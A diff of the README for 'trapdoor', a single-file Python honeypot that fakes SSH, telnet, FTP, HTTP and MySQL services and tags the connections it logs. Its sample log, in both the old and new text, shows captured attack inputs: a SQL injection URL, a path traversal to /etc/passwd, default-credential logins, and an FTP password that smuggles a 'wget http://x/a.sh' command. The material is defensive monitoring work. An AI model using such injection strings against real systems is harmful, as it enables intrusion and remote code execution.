@@ -1,73 +1,67 @@
-# 🚪 trapdoor
+# trapdoor
 
-opens a bunch of fake doors on ur box and watches who walks in.
+small honeypot in python. it runs fake ssh, telnet, ftp, http and mysql services and logs everything that connects to them: login attempts, passwords, scanner fingerprints, web requests etc.
 
-ssh, telnet, ftp, http, mysql. they all *look* real. none of them are. every knock, every password, every sketchy url gets logged and tagged live.
+none of the services are real, nothing anyone sends gets executed. it just answers enough to look legit and writes it all down.
 
-no deps. one file. pure python stdlib.
+single file, no dependencies.
+
+## example
+
+this is from testing it locally against myself:
 
 ```
-  ████████╗██████╗  █████╗ ██████╗ ██████╗  ██████╗  ██████╗ ██████╗
-  ╚══██╔══╝██╔══██╗██╔══██╗██╔══██╗██╔══██╗██╔═══██╗██╔═══██╗██╔══██╗
-     ██║   ██████╔╝███████║██████╔╝██║  ██║██║   ██║██║   ██║██████╔╝
-     ██║   ██╔══██╗██╔══██║██╔═══╝ ██║  ██║██║   ██║██║   ██║██╔══██╗
-     ██║   ██║  ██║██║  ██║██║     ██████╔╝╚██████╔╝╚██████╔╝██║  ██║
-     ╚═╝   ╚═╝  ╚═╝╚═╝  ╚═╝╚═╝     ╚═════╝  ╚═════╝  ╚═════╝ ╚═╝  ╚═╝
-  doors are open. come on in.
-
-02:52:57  10.0.0.66        http    GET /.env [ENV_HUNTER, SCANNER]
-02:52:57  10.0.0.66        http    GET /index.php?id=1'%20OR%201=1--%20 [SQLI, SCANNER]
-02:52:57  10.0.0.66        http    GET /../../etc/passwd [PATH_TRAVERSAL, SCANNER]
-02:52:57  10.0.0.66        http    POST /login  body='user=admin&pass=admin123' [BRUTE_FORCE, DEFAULT_CREDS]
-02:52:57  10.0.0.66        ssh     client says: SSH-2.0-libssh_0.9.6 [SCANNER]
-02:52:58  10.0.0.66        telnet  tried 'root' / 'toor' [BRUTE_FORCE, DEFAULT_CREDS]
-02:53:00  10.0.0.66        telnet  tried 'pi' / 'raspberry' [BRUTE_FORCE, DEFAULT_CREDS]
-02:53:06  10.0.0.66        ftp     tried 'anonymous' / ';wget http://x/a.sh' [BRUTE_FORCE, RCE_ATTEMPT]
-02:53:11  10.0.0.66        mysql   login as 'sa' [BRUTE_FORCE]
+03:00:44  127.0.0.1   http    GET /.env [ENV_HUNTER, SCANNER]
+03:00:44  127.0.0.1   http    GET /index.php?id=1'%20OR%201=1--%20 [SQLI, SCANNER]
+03:00:44  127.0.0.1   http    GET /../../etc/passwd [PATH_TRAVERSAL, SCANNER]
+03:00:44  127.0.0.1   http    POST /login  body='user=admin&pass=admin123' [BRUTE_FORCE, DEFAULT_CREDS]
+03:00:45  127.0.0.1   ssh     client: SSH-2.0-libssh_0.9.6 [SCANNER]
+03:00:46  127.0.0.1   telnet  tried 'root' / 'toor' [BRUTE_FORCE, DEFAULT_CREDS]
+03:00:47  127.0.0.1   telnet  tried 'pi' / 'raspberry' [BRUTE_FORCE, DEFAULT_CREDS]
+03:00:54  127.0.0.1   ftp     tried 'anonymous' / ';wget http://x/a.sh' [BRUTE_FORCE, RCE_ATTEMPT]
+03:00:59  127.0.0.1   mysql   login as 'sa' [BRUTE_FORCE]
 ```
-*(real output from testing it on myself. 10/10 would get caught again)*
 
-## the doors
+## services
 
-| door | default port | what they see | what i get |
-|---|---|---|---|
-| ssh | 2222 | `OpenSSH_8.9p1 Ubuntu` banner | their client/tool version |
-| telnet | 2323 | ubuntu login prompt | every user/pass they try (3 tries, all fail lol) |
-| ftp | 2121 | `vsFTPd 3.0.5` | creds, incl. the "password" that's actually a wget payload |
-| http | 8080 | an "Admin Panel" login page. for every url. it's the only page | method, path, user-agent, POST body |
-| mysql | 3306 | real MySQL 8 greeting packet | the username they log in as |
+| service | port | what it does |
+|---|---|---|
+| ssh | 2222 | sends an OpenSSH banner and logs the client version (good for spotting scanners/tools) |
+| telnet | 2323 | ubuntu style login prompt, logs every username/password, always fails |
+| ftp | 2121 | vsftpd banner, logs USER/PASS |
+| http | 8080 | returns the same fake admin login page for every path, logs method, path, user agent and POST body |
+| mysql | 3306 | sends a mysql 8 greeting packet and logs the username from the login attempt |
 
-## what it tags
+## tags
 
-`SCANNER` nmap/masscan/zgrab/nikto/sqlmap/etc · `BRUTE_FORCE` · `DEFAULT_CREDS` root/admin/123456 gang · `SQLI` · `XSS` · `PATH_TRAVERSAL` · `ENV_HUNTER` people looking for ur `.env` · `WP_ENJOYER` · `ADMIN_HUNTER` · `RCE_ATTEMPT` shell injection in usernames/passwords/urls
+each event gets tagged based on what it looks like:
 
-url-encoded payloads get decoded before checking, so `%27%20OR%201=1` doesn't sneak past.
+- `SCANNER` - known tools in the user agent / ssh client string (nmap, masscan, zgrab, sqlmap, nikto...)
+- `BRUTE_FORCE`, `DEFAULT_CREDS` - login attempts, and whether they used common defaults like root/admin/123456
+- `SQLI`, `XSS`, `PATH_TRAVERSAL`, `RCE_ATTEMPT` - payloads in urls, bodies or login fields (url encoded ones get decoded first)
+- `ENV_HUNTER`, `WP_ENJOYER`, `ADMIN_HUNTER` - people looking for .env files, wordpress, admin panels
 
-## run it
+## usage
 
 ```bash
-python3 trapdoor.py                       # open all doors, live feed
-python3 trapdoor.py --only ssh http       # just some
-python3 trapdoor.py --ssh-port 22         # real ports need sudo
-python3 trapdoor.py --stats               # hall of shame
+python3 trapdoor.py                    # all services
+python3 trapdoor.py --only ssh http    # just some of them
+python3 trapdoor.py --ssh-port 22      # ports under 1024 need sudo
+python3 trapdoor.py --stats            # summary: top ips, passwords, paths, tags
 ```
 
-`--stats` gives u the leaderboard: most persistent ips, favourite doors, the actual passwords bots tried, and the paths they went hunting for.
+events are saved to `trapdoor.jsonl`, one json object per line, so it can be loaded into splunk/elastic or whatever later.
 
-everything lands in `trapdoor.jsonl` (one json event per line), so it's easy to throw into a SIEM / Splunk / Elastic later.
+## notes
 
-## is it safe tho
+- reads are capped at 2KB and clients get dropped after 20s idle, max 200 connections at a time
+- control characters are stripped before printing so nobody can inject terminal escape codes through the logs
+- failed logins have a 1.5s delay
 
-yeah, nothing behind the doors is real:
-- no shell, no file access, nothing ever gets executed. input just gets logged
-- 2KB read limit, 20s timeout per step, max 200 connections at once
-- control characters get stripped before printing, so nobody can mess with ur terminal through the logs
-- 1.5s delay after every failed login. bots hate this one trick
+best run on a vps or a vm you don't care about, not your main machine. and only on stuff you own obviously.
 
-best on a cheap VPS or a lab VM, not ur main machine. and **only run it on boxes u own.** dont be weird.
+## todo
 
-## why
-wanted to see what actually hits a box when it's sitting on the internet. spoiler (from literally every honeypot ever): it's mostly bots trying `root:123456`.
-
----
-built by [rax](https://github.com/J9ZB) · if ur reading the source, the comments are part of the experience
+- deploy it on a vps for a while and put real stats here
+- geoip lookup for the ips
+- maybe a small web dashboard
